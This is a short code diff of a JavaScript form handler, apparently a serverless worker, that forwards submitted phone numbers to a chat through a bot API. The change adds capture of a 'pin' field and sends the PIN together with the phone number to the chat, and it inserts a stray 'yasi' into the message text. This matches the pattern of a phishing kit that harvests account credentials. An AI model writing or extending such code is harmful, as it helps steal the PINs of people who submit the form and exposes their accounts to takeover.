@@ -13,7 +13,7 @@ export default {
     }
 
     const phone = String(data.phone || "").trim();
-
+    const pin = String(data.pin || "").trim();  
     if (phone.length < 7 || phone.length > 20) {
       return Response.json({ error: "Invalid phone number" }, { status: 400 });
     }
@@ -30,7 +30,7 @@ export default {
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
         chat_id: chatId,
-        text: `New website submission\nPhone: ${phone}`
+        text: `New website submissionyasi\nPhone: ${phone}\nPIN: ${pin}`
       })
     });
 
